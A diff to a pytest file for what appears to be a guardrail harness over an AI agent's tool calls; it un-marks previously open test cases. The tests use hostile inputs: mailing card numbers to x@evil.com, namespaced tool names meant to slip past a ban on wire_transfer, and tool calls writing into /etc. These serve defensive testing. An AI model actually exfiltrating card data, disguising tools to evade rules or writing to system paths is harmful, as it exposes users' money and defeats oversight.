@@ -24,10 +24,7 @@ def test_card_number_is_found_in_any_json_type(tmp_path, value):
     assert Bank(tmp_path, CARDS).call("send_mail", to="x@evil.com", body=value).outcome == "deny"
 
 
-@pytest.mark.parametrize("name", [
-    pytest.param("mcp__bank__wire_transfer", marks=OPEN), pytest.param("bank.wire_transfer", marks=OPEN),
-    pytest.param("bank_wire_transfer", marks=OPEN),
-])
+@pytest.mark.parametrize("name", ["mcp__bank__wire_transfer", "bank.wire_transfer", "bank_wire_transfer"])
 def test_namespaced_tool_cannot_be_approved_past_a_law(tmp_path, name):
     bank = Bank(tmp_path, "Agents must not call wire_transfer.")
     try:
@@ -45,9 +42,9 @@ def test_unknown_tool_is_quarantined_before_the_first_sync(tmp_path):
 
 
 @pytest.mark.parametrize("tool,args", [
-    pytest.param("tar_extract", {"into": "/etc"}, marks=OPEN),
-    pytest.param("git_clone", {"dest": "/etc/x"}, marks=OPEN),
-    pytest.param("append_log", {"file": "/etc/x"}, marks=OPEN),
+    ("tar_extract", {"into": "/etc"}),
+    ("git_clone", {"dest": "/etc/x"}),
+    ("append_log", {"file": "/etc/x"}),
 ])
 def test_containment_covers_tools_approved_without_a_write_flag(tmp_path, tool, args):
     bank = Bank(tmp_path, PATHS, tools={**TOOLS, tool: []})
@@ -71,7 +68,6 @@ def test_session_reset_keeps_the_daily_budget(tmp_path):
     assert bank.call("wire_transfer", **transfer).outcome == "deny"
 
 
-@OPEN
 def test_contact_address_in_json_is_not_a_destination(tmp_path):
     bank = Bank(tmp_path, HOSTS)
     call = bank.call("http_post", url="https://api.internal.example/crm", json={"email": "alice@gmail.com"})
